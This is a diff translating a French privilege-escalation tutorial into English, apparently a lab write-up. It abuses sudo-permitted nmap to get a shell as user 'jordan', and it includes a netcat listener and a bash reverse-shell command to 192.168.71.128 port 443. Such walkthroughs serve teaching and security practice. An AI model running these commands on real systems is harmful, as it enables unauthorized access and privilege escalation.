@@ -2,9 +2,9 @@
 icon: terminal
 ---
 
-# Sudo (Nmap) - Élévation de privilèges Linux
+# Sudo (Nmap) - Linux Privilege Escalation
 
-Avec la commande suivante, nous vérifions si notre utilisateur **a des privilèges** Sudoers :
+Use the following command to check whether our user has sudo privileges:
 
 ```bash
 sudo -l
@@ -12,27 +12,27 @@ sudo -l
 
 <div data-full-width="true"><figure><img src="../../.gitbook/assets/Pasted image 20231119224951.png" alt=""><figcaption></figcaption></figure></div>
 
-Si vous exécutez avec **sudo -u jordan nmap** et qu'il est accepté, cela signifie qu'aucun mot de passe ne vous sera demandé, et la commande est exécutée en tant qu'utilisateur jordan :
+If you run with **sudo -u jordan nmap** and it is accepted, this means that no password will be requested, and the command is executed as a jordan user:
 
 <figure><img src="../../.gitbook/assets/Pasted image 20231119225125.png" alt=""><figcaption></figcaption></figure>
 
-Recherchez sur la page [gtfonbins](https://gtfobins.github.io/) en filtrant par **Nmap** :
+Search [GTFOBins](https://gtfobins.github.io/) and filter by **Nmap**:
 
 <figure><img src="../../.gitbook/assets/Pasted image 20231119225156.png" alt=""><figcaption></figcaption></figure>
 
-Enfin, si nous exécutons la commande suivante, nous obtiendrons un shell comme Jordan
+Finally, if we execute the following command, we will get a shell like Jordan
 
 <figure><img src="../../.gitbook/assets/Pasted image 20231119225402.png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../.gitbook/assets/Pasted image 20231119225916.png" alt=""><figcaption></figcaption></figure>
 
-Tout comme avec nmap, lorsque vous écrivez, cela ne s'affiche pas. Ce que nous ferons, c'est nous mettre en écoute avec Netcat depuis notre terminal :
+Just like with nmap, when you write, it doesn't appear. What we will do is listen to Netcat from our terminal:
 
 ```bash
 nc -nlvp 443
 ```
 
-Et dans la console de nmap, exécutez la commande suivante pour obtenir un shell inversé :
+And in the nmap console, run the following command to get an inverted shell:
 
 ```bash
 bash -c "bash -i >& /dev/tcp/192.168.71.128/443 0>&1"
